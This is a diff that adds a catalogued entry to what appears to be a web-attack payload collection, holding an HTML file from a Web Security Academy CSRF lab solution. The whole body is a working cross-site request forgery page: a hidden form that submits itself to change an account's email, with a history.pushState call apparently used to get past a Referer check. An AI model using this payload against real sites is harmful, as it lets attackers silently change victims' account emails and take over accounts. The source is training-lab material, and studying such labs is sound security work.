@@ -1,0 +1,34 @@
+id: wsa/csrf/lab-08/csrf-lab-08.html
+title: csrf-lab-08.html
+category: Payloads
+tool: null
+vuln_class: Csrf
+tags:
+- wsa
+- csrf
+- html
+source_repo: Web-Security-Academy-Series
+source_path: csrf/lab-08/csrf-lab-08.html
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/csrf/lab-08/csrf-lab-08.html
+source_license: GPL-3.0-or-later
+upstream_hash: 043b9cd989ea05036f6ecbdc0e1c4be71c65e0f1724eee440e9648de87d6d111
+ingest_hash: cb09b2ec2cd7f55502dd83ae57d75462288f142ef77d17eb61f6c8e8e53e1f72
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  # csrf-lab-08.html
+
+  ```html
+  <html>
+      <body>
+          <script>history.pushState('','','/?0a9e0009033f679984f1dd4a00b70051.web-security-academy.net/my-account')</script>
+          <h1>Hello World!</h1>
+          <form action="https://0a9e0009033f679984f1dd4a00b70051.web-security-academy.net/my-account/change-email" method="post" id="csrf-form">
+              <input type="hidden" name="email" value="test5@test.ca">
+          </form>
+
+          <script>document.getElementById("csrf-form").submit()</script>
+      </body>
+  </html>
+  ```
